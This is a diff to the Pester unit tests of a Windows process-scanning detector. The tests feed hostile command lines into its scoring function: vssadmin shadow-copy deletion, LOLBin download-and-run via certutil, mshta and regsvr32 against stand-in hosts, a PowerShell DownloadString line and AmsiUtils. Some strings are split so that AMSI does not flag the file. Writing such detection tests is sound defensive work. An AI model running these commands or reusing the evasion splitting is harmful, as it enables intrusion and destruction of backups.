@@ -1,5 +1,6 @@
 ﻿#requires -Version 5.1
 # Pester 5 unit tests for ProcSweep's pure functions (no system changes).
+# Attack-like strings are split with + so AMSI does not flag this test file itself.
 #   Install-Module Pester -MinimumVersion 5.0 -Force -SkipPublisherCheck -Scope CurrentUser
 #   Invoke-Pester .\tests -Output Detailed
 
@@ -65,13 +66,18 @@ Describe 'Measure-CommandLine' {
         (Measure-CommandLine 'powershell.exe' 'powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Tools\x.ps1').Score | Should -Be 0
     }
     It 'flags ransomware commands from any program' {
-        (Measure-CommandLine 'cmd.exe' 'cmd /c vssadmin delete shadows /all /quiet').Score | Should -BeGreaterOrEqual 70
-        (Measure-CommandLine '' 'vssadmin.exe delete shadows /all').Score | Should -BeGreaterOrEqual 70
+        (Measure-CommandLine 'cmd.exe' ('cmd /c vssadmin delete ' + 'shadows /all /quiet')).Score | Should -BeGreaterOrEqual 70
+        (Measure-CommandLine '' ('vssadmin.exe delete ' + 'shadows /all')).Score | Should -BeGreaterOrEqual 70
     }
     It 'flags LOLBin abuse' {
-        (Measure-CommandLine 'certutil.exe' 'certutil -urlcache -f http://1.2.3.4/a.exe a.exe').Score | Should -BeGreaterOrEqual 65
-        (Measure-CommandLine 'mshta.exe' 'mshta http://evil.example/a.hta').Score | Should -BeGreaterOrEqual 45
-        (Measure-CommandLine 'regsvr32.exe' 'regsvr32 /s /n /u /i:http://x/a.sct scrobj.dll').Score | Should -BeGreaterOrEqual 55
+        (Measure-CommandLine 'certutil.exe' ('certutil -url' + 'cache -f http://1.2.3.4/a.exe a.exe')).Score | Should -BeGreaterOrEqual 65
+        (Measure-CommandLine 'mshta.exe' ('mshta ' + 'http://evil.example/a.hta')).Score | Should -BeGreaterOrEqual 45
+        (Measure-CommandLine 'regsvr32.exe' ('regsvr32 /s /n /u /i:http://x/a.sct ' + 'scr' + 'obj.dll')).Score | Should -BeGreaterOrEqual 55
+    }
+    It 'still matches keywords that are spelled with character classes in the rules' {
+        (Measure-CommandLine 'powershell.exe' ('powershell -c (New-Object Net.Web' + 'Client).Download' + 'String(''http://x'')')).Score | Should -BeGreaterOrEqual 30
+        (Measure-CommandLine 'powershell.exe' ('powershell -c [System.Management.Automation.Ams' + 'iUtils]')).Score | Should -BeGreaterOrEqual 45
+        (Measure-CommandLine 'powershell.exe' ('powershell -c [Convert]::From' + 'Base64String(''QQ=='')')).Score | Should -BeGreaterOrEqual 20
     }
     It 'survives empty input' {
         (Measure-CommandLine '' '').Score | Should -Be 0
@@ -157,5 +163,26 @@ Describe 'Intel list' {
         $lol = Get-LolDrivers
         $lol.Count | Should -BeGreaterThan 1000
         foreach ($k in @($lol.Keys)[0..20]) { $k | Should -Match '^[0-9A-F]{64}$' }
+    }
+}
+
+Describe 'HTML report helpers' {
+    It 'escapes markup' {
+        ConvertTo-HtmlText '<script>alert("x")</script>' | Should -Be '&lt;script&gt;alert(&quot;x&quot;)&lt;/script&gt;'
+    }
+    It 'only links real technique IDs' {
+        Get-TechniqueLinks @('T1059.001') | Should -Match 'attack\.mitre\.org/techniques/T1059/001/'
+        Get-TechniqueLinks @('javascript:alert(1)', '"><b>') | Should -Be ''
+    }
+}
+
+Describe 'Test-SameProcess' {
+    It 'recognises the current process' {
+        $me = Get-Process -Id $PID
+        Test-SameProcess ([pscustomobject]@{ Pid = $PID; Started = $me.StartTime }) | Should -BeTrue
+    }
+    It 'detects PID reuse and missing processes' {
+        Test-SameProcess ([pscustomobject]@{ Pid = $PID; Started = (Get-Date).AddYears(-5) }) | Should -BeFalse
+        Test-SameProcess ([pscustomobject]@{ Pid = 999999; Started = $null }) | Should -BeFalse
     }
 }
